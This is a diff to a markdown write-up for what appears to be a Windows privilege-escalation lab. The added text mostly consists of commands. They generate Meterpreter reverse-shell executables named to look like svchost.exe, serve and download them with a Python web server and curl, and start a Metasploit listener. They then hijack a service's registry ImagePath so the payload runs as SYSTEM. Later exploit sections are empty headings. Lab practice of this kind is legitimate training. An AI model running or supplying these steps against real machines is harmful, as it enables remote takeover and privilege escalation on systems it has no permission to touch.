@@ -55,7 +55,61 @@ Windows IP: 10.0.17.56<br>
 ## Task 4 - Exploitation
 **Objective:** Create a payload with msfvenom, start a Metasploit listener, and Elevate ‘champuser’ to the SYSTEM context.<br>
 
-### Creating a Rat
-```msfvenom -p windows/meterpreter/reverse_tcp LHOST=IP LPORT=PORT -f exe > svchost.exe```<br>
-IP=10.0.17.39<br>
-PORT=4444<br>
+### Creating a standalone RAT, Windows Malicious Service, and an MSI payload
+```
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<IP> LPORT=<PORT>-f exe > svchost.exe<br>
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=<IP> LPORT=<PORT> -f exe-service > missing.exe<br>
+```
+IP=Kali's IP<br>
+PORT=your port of choice, probably 4444
+Set up another connection and curl the files:<br>
+KALI:<br>
+```
+python3 -m http.server 8000
+```
+WINDOWS:<br>
+```
+curl.exe http://10.0.17.39:8000/svchost.exe -o svchost.exe
+curl.exe http://10.0.17.39:8000/missing.exe -o missing.exe
+```
+
+Now back on Kali, open msf console:
+```
+msfconsole -q
+```
+In the msfconsole:
+```
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set LHOST <IP>
+set LPORT <PORT>
+show options
+exploit -j
+```
+Then if you want to confirm it's running in the background:
+```
+jobs
+```
+You should see something like this:<br>
+<img width="613" height="120" alt="{74B16F51-2B90-4444-AAD9-7198568930CF}" src="https://github.com/user-attachments/assets/dbadf0eb-95d8-4fc4-a18e-80e7d2d1e2fc" />
+## Exploiting Privileges 
+
+***
+
+### Exploit 1 - Weak Registry Permissions
+Repoint the registry key directly to your existing exe<br>
+```
+sc.exe qc RegSvc
+Set-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Services\RegSvc" -Name "ImagePath" -Value "C:\Users\champuser\svchost.exe"
+sc.exe start RegSvc
+```
+(We are using the full "sc.exe" instead of just "sc" because Windows interprets that as "Set-Content" which was the biggest headache to figure out)<br>
+Watch Metasploit listener for a callback.<br>
+
+***
+
+### Exploit 2 - Weak Service Permissions
+
+***
+
+### Exploit 3 - Missing Service Binary
